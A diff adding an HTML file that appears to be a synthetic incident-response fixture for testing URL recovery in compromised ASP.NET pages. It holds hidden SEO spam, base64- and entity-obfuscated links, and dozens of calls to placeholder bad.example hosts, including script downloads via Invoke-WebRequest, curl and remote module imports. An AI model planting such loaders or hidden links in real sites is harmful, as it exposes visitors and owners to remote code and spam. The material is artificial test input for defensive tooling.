@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Sanitized IR composite sample — ASP.NET multi-carrier (#90)</title>
+  <!-- nopCommerce OrchardCore RestSharp Flurl IHttpClientFactory EngineContext BOOT-INF -->
+</head>
+<body>
+<footer class="site-footer">
+  <div style="position:absolute;left:-9999px;font-size:1px">
+    <a href="https://acomp90-hide.bad.example/seo">spam</a>
+  </div>
+<%
+' Sanitized multi-stack ASP.NET / classic ASP IR leftovers (defensive absolute-URL recovery only)
+Server.Transfer("https://acomp90-transfer.bad.example/t.aspx")
+Server.Execute("https://acomp90-execute.bad.example/e.aspx")
+Dim wc As New System.Net.WebClient()
+wc.DownloadString("https://acomp90-dlstr.bad.example/s")
+wc.DownloadFile("https://acomp90-dlfile.bad.example/f.bin", "C:\temp\f.bin")
+wc.DownloadData("https://acomp90-dldata.bad.example/blob")
+wc.OpenRead("https://acomp90-openread.bad.example/stream")
+Dim req = System.Net.WebRequest.Create("https://acomp90-wreq.bad.example/r")
+Dim hwr = System.Net.HttpWebRequest.Create("https://acomp90-hwr.bad.example/api")
+Dim client As New System.Net.Http.HttpClient()
+Await client.GetAsync("https://acomp90-getasync.bad.example/a")
+Await client.GetStringAsync("https://acomp90-getstr.bad.example/g")
+Await client.PostAsync("https://acomp90-postasync.bad.example/p", Nothing)
+Dim rs = New RestSharp.RestClient("https://acomp90-restsharp.bad.example/")
+rs.Execute(New RestSharp.RestRequest("https://acomp90-restreq.bad.example/x"))
+Await "https://acomp90-flurl.bad.example/y".GetAsync()
+Response.Redirect("https://acomp90-redir.bad.example/out")
+Response.AddHeader("Location", "https://acomp90-addheader.bad.example/loc")
+Response.AppendHeader("Location", "https://acomp90-appendheader.bad.example/loc")
+return Redirect("https://acomp90-mvc-redir.bad.example/m")
+return RedirectPermanent("https://acomp90-mvc-redirperm.bad.example/mp")
+return Results.Redirect("https://acomp90-minimal-redir.bad.example/min")
+Process.Start("curl", "https://acomp90-process.bad.example/r")
+Set http = CreateObject("WinHttp.WinHttpRequest.5.1")
+http.Open "GET", "https://acomp90-winhttp.bad.example/w", False
+Set xmlhttp = CreateObject("MSXML2.ServerXMLHTTP")
+xmlhttp.Open "GET", "https://acomp90-msxml.bad.example/m", False
+Invoke-WebRequest -Uri "https://acomp90-iwr.bad.example/b.ps1" -OutFile x.ps1
+Invoke-RestMethod -Uri "https://acomp90-irm.bad.example/c.json"
+Start-BitsTransfer -Source "https://acomp90-bits.bad.example/d.bin" -Destination d.bin
+%>
+<script runat="server">
+Html.Raw("<a href=\"https://acomp90-htmlraw.bad.example/raw\">x</a>");
+Page.ClientScript.RegisterClientScriptInclude(typeof(Page), "x", "https://acomp90-reginc.bad.example/a.js");
+ScriptManager.RegisterStartupScript(this, GetType(), "y", "location='https://acomp90-sm.bad.example/s'", true);
+var u = ResolveUrl("https://acomp90-resolve.bad.example/r");
+HyperLink1.NavigateUrl = "https://acomp90-nav.bad.example/n";
+var decoded = Encoding.UTF8.GetString(Convert.FromBase64String("aHR0cHM6Ly9hY29tcDkwLWI2NC5iYWQuZXhhbXBsZS9i"));
+</script>
+  <!-- comment-injected .NET-style base64 dump -->
+  <!-- Convert.FromBase64String("aHR0cHM6Ly9hY29tcDkwLWNvbW1lbnQuYmFkLmV4YW1wbGUvZA==") -->
+  <!-- double-escaped entity SEO spam -->
+  <div style="display:none">&amp;#104;&amp;#116;&amp;#116;&amp;#112;&amp;#115;&amp;#58;&amp;#47;&amp;#47;&amp;#97;&amp;#99;&amp;#111;&amp;#109;&amp;#112;&amp;#57;&amp;#48;&amp;#45;&amp;#101;&amp;#110;&amp;#116;&amp;#46;&amp;#98;&amp;#97;&amp;#100;&amp;#46;&amp;#101;&amp;#120;&amp;#97;&amp;#109;&amp;#112;&amp;#108;&amp;#101;&amp;#47;&amp;#101;</div>
+  <script>
+  fetch("https://acomp90-fetch.bad.example/b");
+  navigator.sendBeacon("https://acomp90-beacon.bad.example/h");
+  new EventSource("https://acomp90-es.bad.example/live");
+  document.body.insertAdjacentHTML("beforeend", '<a href="https://acomp90-dom.bad.example/d">x</a>');
+  var l = document.createElement('link');
+  l.href = "https://acomp90-linkel.bad.example/s.css";
+  document.write('<img src="https://acomp90-write.bad.example/p.gif">');
+  import("https://acomp90-import.bad.example/remote.js");
+  </script>
+  <style>.x::after{content:url("https://acomp90-css.bad.example/c");}</style>
+  <script type="importmap">
+  {"imports":{"x":"https://acomp90-impmap.bad.example/m.js"}}
+  </script>
+  <link rel="modulepreload" href="https://acomp90-modpreload.bad.example/e.js">
+</footer>
+</body>
+</html>
